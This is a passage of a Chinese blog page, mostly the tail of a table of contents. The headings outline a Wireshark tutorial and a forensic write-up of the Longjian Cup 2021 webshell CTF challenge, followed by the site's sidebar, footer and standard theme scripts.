class="toc-text">保存数据</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%95%8C%E9%9D%A2%E4%BB%8B%E7%BB%8D"><span class="toc-number">2.4.</span> <span class="toc-text">界面介绍</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%9F%BA%E7%A1%80%E6%93%8D%E4%BD%9C"><span class="toc-number"></span> <span class="toc-text">基础操作</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%B0%83%E6%95%B4%E7%95%8C%E9%9D%A2%E5%A4%A7%E5%B0%8F"><span class="toc-number">1.</span> <span class="toc-text">调整界面大小</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%AE%BE%E7%BD%AE%E6%98%BE%E7%A4%BA%E5%88%97"><span class="toc-number">2.</span> <span class="toc-text">设置显示列</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%AE%BE%E7%BD%AE%E6%97%B6%E9%97%B4"><span class="toc-number">3.</span> <span class="toc-text">设置时间</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%A0%87%E8%AE%B0%E6%95%B0%E6%8D%AE%E5%8C%85"><span class="toc-number">4.</span> <span class="toc-text">标记数据包</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%AF%BC%E5%87%BA%E6%95%B0%E6%8D%AE%E5%8C%85"><span class="toc-number">5.</span> <span class="toc-text">导出数据包</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%BC%80%E5%90%AF%E6%B7%B7%E6%9D%82%E6%A8%A1%E5%BC%8F"><span class="toc-number">6.</span> <span class="toc-text">开启混杂模式</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E8%BF%87%E6%BB%A4%E5%99%A8%E6%93%8D%E4%BD%9C"><span class="toc-number"></span> <span class="toc-text">过滤器操作</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%8A%93%E5%8C%85%E8%BF%87%E6%BB%A4%E5%99%A8"><span class="toc-number">1.</span> <span class="toc-text">抓包过滤器</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#1%E3%80%81BPF-%E8%AF%AD%E6%B3%95%E5%9B%9B%E5%A4%A7%E8%A6%81%E7%B4%A0"><span class="toc-number">1.1.</span> <span class="toc-text">1、BPF 语法四大要素</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2%E3%80%81%E4%BD%BF%E7%94%A8%E6%96%B9%E5%BC%8F"><span class="toc-number">1.2.</span> <span class="toc-text">2、使用方式</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%98%BE%E7%A4%BA%E8%BF%87%E6%BB%A4%E5%99%A8"><span class="toc-number">2.</span> <span class="toc-text">显示过滤器</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#1%E3%80%81%E8%AF%AD%E6%B3%95%E4%BA%94%E5%A4%A7%E8%A6%81%E7%B4%A0"><span class="toc-number">2.1.</span> <span class="toc-text">1、语法五大要素</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2%E3%80%81%E4%BD%BF%E7%94%A8%E6%96%B9%E5%BC%8F-1"><span class="toc-number">2.2.</span> <span class="toc-text">2、使用方式</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E6%95%B0%E6%8D%AE%E5%8C%85%E5%90%AB%E4%B9%89"><span class="toc-number"></span> <span class="toc-text">数据包含义</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E9%99%87%E5%89%91%E6%9D%AF-2021"><span class="toc-number">1.</span> <span class="toc-text">陇剑杯 2021</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%AE%A1%E7%BD%91%E5%9F%BA%E7%A1%80"><span class="toc-number">2.</span> <span class="toc-text">计网基础</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#1%E3%80%81HTTP-%E4%B9%8B%E5%89%8D%E8%A6%81%E6%9C%89-TCP-%E8%BF%9E%E6%8E%A5"><span class="toc-number">2.1.</span> <span class="toc-text">1、HTTP 之前要有 TCP 连接</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2%E3%80%81%E9%80%89%E4%B8%AD%E7%AB%AF%E5%8F%A3%E4%B8%AD%E7%9A%84%EF%BC%9A-8081-%E2%86%92-58201-%E9%82%A3%E4%B8%AA%E6%98%AF%E6%9C%8D%E5%8A%A1%E7%AB%AF%EF%BC%9F"><span class="toc-number">2.2.</span> <span class="toc-text">2、选中端口中的： 8081 →  58201 那个是服务端？</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#3%E3%80%81%E7%AB%AF%E5%8F%A3%E7%8E%B0%E8%B1%A1%EF%BC%9A%E9%AB%98%E4%BD%8D%E7%AB%AF%E5%8F%A3-58201-%E2%86%92-8081"><span class="toc-number">2.3.</span> <span class="toc-text">3、端口现象：高位端口 58201 → 8081</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%A0%91%E5%BD%A2%E5%B1%95%E5%BC%80%E5%8D%8F%E8%AE%AE%E6%A0%88"><span class="toc-number">3.</span> <span class="toc-text">树形展开协议栈</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%AC%AC%E4%B8%80%E5%B1%82%EF%BC%9AFrame%EF%BC%88%E5%B8%A7%E8%AE%B0%E5%BD%95%EF%BC%8C%E4%B8%8D%E6%98%AF%E7%BD%91%E7%BB%9C%E5%8D%8F%E8%AE%AE%EF%BC%89"><span class="toc-number">3.1.</span> <span class="toc-text">第一层：Frame（帧记录，不是网络协议）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%AC%AC%E4%BA%8C%E5%B1%82%EF%BC%9ANull-Loopback"><span class="toc-number">3.2.</span> <span class="toc-text">第二层：Null&#x2F;Loopback</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%AC%AC%E4%B8%89%E5%B1%82%EF%BC%9AInternet-Protocol-Version-4%EF%BC%88IPv4-%E7%BD%91%E7%BB%9C%E5%B1%82%EF%BC%89"><span class="toc-number">3.3.</span> <span class="toc-text">第三层：Internet Protocol Version 4（IPv4 网络层）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%AC%AC%E5%9B%9B%E5%B1%82%EF%BC%9ATransmission-Control-Protocol%EF%BC%88TCP-%E4%BC%A0%E8%BE%93%E5%B1%82%EF%BC%89"><span class="toc-number">3.4.</span> <span class="toc-text">第四层：Transmission Control Protocol（TCP 传输层）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%9C%80%E4%B8%8B%E6%96%B9%E5%8D%81%E5%85%AD%E8%BF%9B%E5%88%B6%E9%9D%A2%E6%9D%BF%EF%BC%88Packet-Bytes%EF%BC%89"><span class="toc-number">3.5.</span> <span class="toc-text">最下方十六进制面板（Packet Bytes）</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%8B%A5%E4%B8%BA-HTTP-%E7%8E%AF%E5%A2%83%E4%B8%8B%E7%9A%84%E5%8D%8F%E8%AE%AE%E6%A0%88%EF%BC%9A"><span class="toc-number">4.</span> <span class="toc-text">若为 HTTP 环境下的协议栈：</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%B8%80%E3%80%81-Reassembled-TCP-Segments"><span class="toc-number">4.1.</span> <span class="toc-text">一、[Reassembled TCP Segments]</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BA%8C%E3%80%81Hypertext-Transfer-Protocol"><span class="toc-number">4.2.</span> <span class="toc-text">二、Hypertext Transfer Protocol</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%B8%89%EF%BC%88%E4%BA%8C-%E4%B8%80%EF%BC%89%E3%80%81HTTP-%E6%B6%88%E6%81%AF%E4%BD%93%EF%BC%88body%EF%BC%89%E7%9A%84%E8%BD%BD%E8%8D%B7%E8%A7%A3%E6%9E%90%E5%B8%B8%E8%A7%81%E7%BB%93%E6%9E%9C"><span class="toc-number">4.3.</span> <span class="toc-text">三（二.一）、HTTP 消息体（body）的载荷解析常见结果</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%80%BB%E7%BB%93"><span class="toc-number">4.4.</span> <span class="toc-text">总结</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E7%8C%AA%E7%8C%AA-HTTP-%E6%B5%81%EF%BC%9A"><span class="toc-number">5.</span> <span class="toc-text">猪猪 HTTP 流：</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%B8%80%E3%80%81%E8%BF%BD%E8%B8%AA-HTTP-%E6%B5%81%EF%BC%88Follow-HTTP-Stream%EF%BC%89%E6%98%AF%E4%BB%80%E4%B9%88"><span class="toc-number">5.1.</span> <span class="toc-text">一、追踪 HTTP 流（Follow HTTP Stream）是什么</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%BA%8C%E3%80%81%E6%A0%87%E5%87%86%E6%93%8D%E4%BD%9C%E8%B7%AF%E5%BE%84%EF%BC%88%E4%B8%89%E6%9D%A1%E4%BB%BB%E9%80%89%E5%85%B6%E4%B8%80%EF%BC%89"><span class="toc-number">5.2.</span> <span class="toc-text">二、标准操作路径（三条任选其一）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%B8%89%E3%80%81%E5%BC%B9%E7%AA%97%E7%95%8C%E9%9D%A2%E8%AF%B4%E6%98%8E%EF%BC%88%E9%87%8D%E7%82%B9%EF%BC%89"><span class="toc-number">5.3.</span> <span class="toc-text">三、弹窗界面说明（重点）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%9B%9B%E3%80%81%E5%8E%9F%E7%90%86%E8%A1%A5%E5%85%85%E6%80%BB%E7%BB%93"><span class="toc-number">5.4.</span> <span class="toc-text">四、原理补充总结</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#TCP-34%EF%BC%88%E5%B8%A6%E5%BA%8F%E5%8F%B7%E3%80%81%E6%A0%87%E5%BF%97%E3%80%81%E5%8F%82%E6%95%B0%E5%8F%98%E5%8C%96%EF%BC%89"><span class="toc-number"></span> <span class="toc-text">TCP 34（带序号、标志、参数变化）</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#TCP-%E4%B8%89%E6%AC%A1%E6%8F%A1%E6%89%8B-%E5%9B%9B%E6%AC%A1%E6%8C%A5%E6%89%8B"><span class="toc-number">1.</span> <span class="toc-text">TCP 三次握手 + 四次挥手</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B8%89%E6%AC%A1%E6%8F%A1%E6%89%8B-%E2%80%94%E2%80%94-%E5%BB%BA%E7%AB%8B%E8%BF%9E%E6%8E%A5"><span class="toc-number">2.</span> <span class="toc-text">三次握手 —— 建立连接</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%AC%AC-1-%E5%8C%85%EF%BC%9A%E5%AE%A2%E6%88%B7%E7%AB%AF-%E2%86%92-%E6%9C%8D%E5%8A%A1%E7%AB%AF-%E3%80%90SYN%E3%80%91"><span class="toc-number">2.1.</span> <span class="toc-text">第 1 包：客户端 → 服务端 【SYN】</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%AC%AC-2-%E5%8C%85%EF%BC%9A%E6%9C%8D%E5%8A%A1%E7%AB%AF-%E2%86%92-%E5%AE%A2%E6%88%B7%E7%AB%AF-%E3%80%90SYN-ACK%E3%80%91"><span class="toc-number">2.2.</span> <span class="toc-text">第 2 包：服务端 → 客户端 【SYN + ACK】</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%AC%AC-3-%E5%8C%85%EF%BC%9A%E5%AE%A2%E6%88%B7%E7%AB%AF-%E2%86%92-%E6%9C%8D%E5%8A%A1%E7%AB%AF-%E3%80%90ACK%E3%80%91"><span class="toc-number">2.3.</span> <span class="toc-text">第 3 包：客户端 → 服务端 【ACK】</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%95%B0%E6%8D%AE%E4%BC%A0%E8%BE%93%E9%98%B6%E6%AE%B5%EF%BC%88%E7%A9%BF%E6%8F%92%E5%9C%A8%E8%BF%99%E9%87%8C%EF%BC%89"><span class="toc-number">3.</span> <span class="toc-text">数据传输阶段（穿插在这里）</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%9B%9B%E6%AC%A1%E6%8C%A5%E6%89%8B-%E2%80%94%E2%80%94-%E5%85%B3%E9%97%AD%E8%BF%9E%E6%8E%A5"><span class="toc-number">4.</span> <span class="toc-text">四次挥手 —— 关闭连接</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%AC%AC-1-%E5%8C%85%EF%BC%9A%E4%B8%BB%E5%8A%A8%E5%85%B3%E9%97%AD%E6%96%B9-%E2%86%92-%E5%8F%A6%E4%B8%80%E6%96%B9-%E3%80%90FIN-ACK%E3%80%91"><span class="toc-number">4.1.</span> <span class="toc-text">第 1 包：主动关闭方 → 另一方 【FIN + ACK】</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%AC%AC-2-%E5%8C%85%EF%BC%9A%E5%AF%B9%E6%96%B9%E5%9B%9E%E5%A4%8D-%E3%80%90ACK%E3%80%91"><span class="toc-number">4.2.</span> <span class="toc-text">第 2 包：对方回复 【ACK】</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%AC%AC-3-%E5%8C%85%EF%BC%9A%E5%AF%B9%E6%96%B9%E5%8F%91%E5%AE%8C%E5%89%A9%E4%BD%99%E6%95%B0%E6%8D%AE%E4%B9%8B%E5%90%8E%EF%BC%8C%E5%8F%91%E9%80%81-%E3%80%90FIN-ACK%E3%80%91"><span class="toc-number">4.3.</span> <span class="toc-text">第 3 包：对方发完剩余数据之后，发送 【FIN + ACK】</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%AC%AC-4-%E5%8C%85%EF%BC%9A%E5%8F%91%E8%B5%B7%E5%85%B3%E9%97%AD%E7%9A%84%E4%B8%80%E6%96%B9%E5%9B%9E%E5%A4%8D-%E3%80%90ACK%E3%80%91"><span class="toc-number">4.4.</span> <span class="toc-text">第 4 包：发起关闭的一方回复 【ACK】</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E7%BB%86%E8%8A%82"><span class="toc-number">5.</span> <span class="toc-text">细节</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%BF%AB%E9%80%9F%E5%AF%B9%E7%85%A7"><span class="toc-number">5.1.</span> <span class="toc-text">快速对照</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E6%95%B0%E6%8D%AE%E5%8C%85%E7%9D%80%E8%89%B2"><span class="toc-number"></span> <span class="toc-text">数据包着色</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#NSSCTF-MISC-%E2%80%94-%E9%99%87%E5%89%91%E6%9D%AF-2021-webshell"><span class="toc-number"></span> <span class="toc-text">NSSCTF(MISC) — [陇剑杯 2021] webshell</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E9%97%AE%E4%B8%80%EF%BC%9A%E6%89%BE%E5%87%BA%E9%BB%91%E5%AE%A2%E7%99%BB%E5%BD%95%E7%B3%BB%E7%BB%9F%E4%BD%BF%E7%94%A8%E7%9A%84%E5%AF%86%E7%A0%81%EF%BC%9A"><span class="toc-number">1.</span> <span class="toc-text">问一：找出黑客登录系统使用的密码：</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E9%97%AE%E4%BA%8C%EF%BC%9A%E9%BB%91%E5%AE%A2%E4%BF%AE%E6%94%B9%E4%BA%86%E4%B8%80%E4%B8%AA%E6%97%A5%E5%BF%97%E6%96%87%E4%BB%B6%EF%BC%8C%E6%96%87%E4%BB%B6%E7%9A%84%E7%9A%84%E7%BB%9D%E5%AF%B9%E8%B7%AF%E5%BE%84%E6%98%AF%E4%BB%80%E4%B9%88"><span class="toc-number">2.</span> <span class="toc-text">问二：黑客修改了一个日志文件，文件的的绝对路径是什么</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E9%97%AE%E4%B8%89%EF%BC%9A%E9%BB%91%E5%AE%A2%E6%94%BB%E5%85%A5%E7%BD%91%E7%AB%99%E5%90%8E%EF%BC%8C%E8%8E%B7%E5%8F%96%E5%88%B0%E7%9A%84%E6%9D%83%E9%99%90%E5%90%8D%E5%AD%97%E6%98%AF%E4%BB%80%E4%B9%88"><span class="toc-number">3.</span> <span class="toc-text">问三：黑客攻入网站后，获取到的权限名字是什么</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#www-data-%E6%98%AF%E4%BB%80%E4%B9%88%EF%BC%9F"><span class="toc-number">3.1.</span> <span class="toc-text">www-data 是什么？</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E9%97%AE%E5%9B%9B%EF%BC%9A%E9%BB%91%E5%AE%A2%E5%86%99%E5%85%A5%E7%BD%91%E7%AB%99%E7%9A%84%E6%9C%A8%E9%A9%AC%E6%96%87%E4%BB%B6%E5%90%8D%E6%98%AF%E4%BB%80%E4%B9%88"><span class="toc-number">4.</span> <span class="toc-text">问四：黑客写入网站的木马文件名是什么</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%96%B9%E6%B3%95%E4%B8%80%E3%80%81%E6%98%BE%E7%A4%BA%E8%BF%87%E6%BB%A4%E5%99%A8%EF%BC%8C%E7%9B%B4%E6%8E%A5%E6%8A%93%E7%89%B9%E5%BE%81%EF%BC%88Wireshark-%E9%A1%B6%E9%83%A8%E8%BF%87%E6%BB%A4%E6%A1%86%EF%BC%89"><span class="toc-number">4.1.</span> <span class="toc-text">方法一、显示过滤器，直接抓特征（Wireshark 顶部过滤框）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%96%B9%E6%B3%95%E4%BA%8C%E3%80%81%E5%9C%A8%E5%B7%B2%E7%BB%8F%E8%BF%87%E6%BB%A4%E5%87%BA%E6%9D%A5%E7%9A%84-HTTP-%E5%8C%85%E9%87%8C%E6%90%9C%E7%B4%A2%E5%AD%97%E7%AC%A6%E4%B8%B2%EF%BC%88%E6%9F%A5%E6%89%BE%E5%88%86%E7%BB%84%EF%BC%89"><span class="toc-number">4.2.</span> <span class="toc-text">方法二、在已经过滤出来的 HTTP 包里搜索字符串（查找分组）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%96%B9%E6%B3%95%E4%B8%89%E3%80%81%E8%BF%BD%E8%B8%AA-HTTP-%E6%B5%81%EF%BC%8C%E5%9C%A8%E6%B5%81%E7%AA%97%E5%8F%A3%E5%86%85%E6%90%9C%E7%B4%A2"><span class="toc-number">4.3.</span> <span class="toc-text">方法三、追踪 HTTP 流，在流窗口内搜索</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E9%97%AE%E4%BA%94%EF%BC%9A%E9%BB%91%E5%AE%A2%E6%9C%89%E4%B8%80%E4%B8%AA%E6%8E%A7%E5%88%B6%E6%9C%A8%E9%A9%AC%E7%9A%84%E5%B7%A5%E5%85%B7%EF%BC%8C%E6%89%BE%E5%88%B0%E8%BF%99%E4%B8%AA%E5%B7%A5%E5%85%B7%E7%9A%84IP%E5%9C%B0%E5%9D%80"><span class="toc-number">5.</span> <span class="toc-text">问五：黑客有一个控制木马的工具，找到这个工具的IP地址</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%95%B4%E4%BD%93%E6%80%9D%E8%B7%AF%EF%BC%9A"><span class="toc-number">5.1.</span> <span class="toc-text">整体思路：</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%96%B9%E6%B3%95%EF%BC%9A"><span class="toc-number">5.2.</span> <span class="toc-text">方法：</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E9%97%AE%E5%85%AD%EF%BC%9A%E9%BB%91%E5%AE%A2%E4%BD%BF%E7%94%A8%E4%BA%86sock5-%E5%AE%83%E7%9A%84%E8%B4%A6%E5%8F%B7%E5%92%8C%E5%AF%86%E7%A0%81%E6%98%AF%E5%A4%BA%E5%B0%91-%E8%B4%A6%E5%8F%B7%E5%92%8C%E5%AF%86%E7%A0%81%E8%BF%9E%E7%9D%80%E5%86%99%EF%BC%8C%E4%BD%9C%E4%B8%BAflag"><span class="toc-number">6.</span> <span class="toc-text">问六：黑客使用了sock5,它的账号和密码是夺少,账号和密码连着写，作为flag</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%B0%8F%E7%BB%93"><span class="toc-number">7.</span> <span class="toc-text">小结</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%86%8D%E6%A2%B3%E7%90%86%E4%B8%80%E6%AC%A1%E4%B8%A4%E6%9D%A1%E6%B5%81%E7%9A%84%E5%88%86%E5%B7%A5%EF%BC%9A"><span class="toc-number">7.1.</span> <span class="toc-text">再梳理一次两条流的分工：</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%B8%A4%E4%B8%AA%E5%93%8D%E5%BA%94%E7%9A%84%E5%90%AB%E4%B9%89%E5%AF%B9%E6%AF%94%EF%BC%9A"><span class="toc-number">7.2.</span> <span class="toc-text">两个响应的含义对比：</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E9%A2%9D%E5%A4%96%E9%87%8D%E8%A6%81%E6%8F%90%E9%86%92%EF%BC%88%E9%80%82%E9%85%8D%E8%BF%99%E9%81%93-CTF%EF%BC%89"><span class="toc-number">7.3.</span> <span class="toc-text">额外重要提醒（适配这道 CTF）</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%8F%82%E8%80%83"><span class="toc-number"></span> <span class="toc-text">参考</span></a></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/Wireshark/" title="Wireshark使用与报文信息含义及陇剑杯杂项webshell题">Wireshark使用与报文信息含义及陇剑杯杂项webshell题</a><time datetime="2026-12-24T17:09:08.038Z" title="发表于 2026-12-25 01:09:08">2026-12-25</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/IRS/" title="应急响应之Windows与Linux主机入侵排查思路汇总（舒嫩版）">应急响应之Windows与Linux主机入侵排查思路汇总（舒嫩版）</a><time datetime="2026-12-21T16:02:56.387Z" title="发表于 2026-12-22 00:02:56">2026-12-22</time></div></div></div></div></div></div></main><footer id="footer" style="background: transparent;"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2024 - 2026 By Teaaa</span><span class="framework-info"><span>框架 </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 7.3.0</a><span class="footer-separator">|</span><span>主题 </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.7.1.260810</a></span></div><div class="footer_custom_text">navy~</div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.7.1.260810"></script><script src="/js/main.js?v=5.7.1.260810"></script><div class="js-pjax"></div><script defer="defer" id="fluttering_ribbon" mobile="true" src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/dist/canvas-fluttering-ribbon.min.js"></script><script id="canvas_nest" defer="defer" color="220,100,40" opacity="0.7" zIndex="-1" count="99" mobile="false" src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/dist/canvas-nest.min.js"></script><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script><div id="local-search"><div class="search-dialog"><nav class="search-nav"><span class="search-dialog-title">搜索</span><i class="fas fa-spinner fa-pulse" id="loading-status" hidden="hidden"></i><button class="search-close-button"><i class="fas fa-times"></i></button></nav><div class="text-center" id="loading-database"><i class="fas fa-spinner fa-pulse"></i><span>  数据加载中</span></div><div class="local-search-input"><input placeholder="搜索文章" type="text"/></div><hr/><div id="local-search-results"></div><div class="ais-Pagination" id="local-search-pagination" style="display:none;"><ul class="ais-Pagination-list"></ul></div><div id="local-search-stats"></div></div><div id="search-mask"></div><script src="/js/search/local-search.js?v=5.7.1.260810"></script></div></div></body></html>
